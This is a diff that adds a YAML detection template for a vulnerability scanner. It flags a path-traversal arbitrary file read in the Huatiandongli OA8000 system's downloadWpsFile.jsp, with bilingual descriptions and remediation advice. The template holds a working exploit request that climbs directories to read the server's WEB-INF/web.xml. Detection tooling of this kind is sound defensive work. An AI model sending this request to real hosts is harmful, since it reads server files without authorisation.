@@ -1,0 +1,64 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0127
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /OAapp/jsp/downloadWpsFile.jsp?fileName=../../../../../../htoa/Tomcat/webapps/ROOT/WEB-INF/web.xml
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      <web-app
+      <servlet
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 华天动力OA系统downloadWpsFile存在任意文件读取漏洞
+    Description: "```yaml\nGET /OAapp/jsp/downloadWpsFile.jsp?fileName=../../../../../../htoa/Tomcat/webapps/ROOT/WEB-INF/web.xml HTTP/2\nHost: \nUser-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3)AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15\nAccept-Encoding: gzip, deflate\n```\n响应体出现 `<web-app`、`<servlet`（Java web.xml 根元素）——文件内容被读出来了，是硬证据。\n只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。\n扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。"
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 指纹：app="华天动力-OA8000"
+  en:
+    Name: Huatiandongli OA System downloadWpsFile Arbitrary File Read Vulnerability
+    Description: "```yaml\nGET /OAapp/jsp/downloadWpsFile.jsp?fileName=../../../../../../htoa/Tomcat/webapps/ROOT/WEB-INF/web.xml HTTP/2\nHost: \nUser-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3)AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15\nAccept-Encoding: gzip, deflate\n```\nThe response body contains `<web-app`, `<servlet` (Java web.xml root elements) — the file content was read out, which is hard evidence.\nRead-only, no writes, no side effects; no match when the target normalizes the path or a WAF blocks it; if the requested filename does not match the signature (e.g., a different file was actually read), please supplement Content according to the target file."
+    Solution: Validate file path parameters against a whitelist and normalize them (reject `..`); do not concatenate user input directly into file paths; run the web process with least privilege and restrict readable directories.
+    AffectedProducts: 'Fingerprint: app="华天动力-OA8000"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
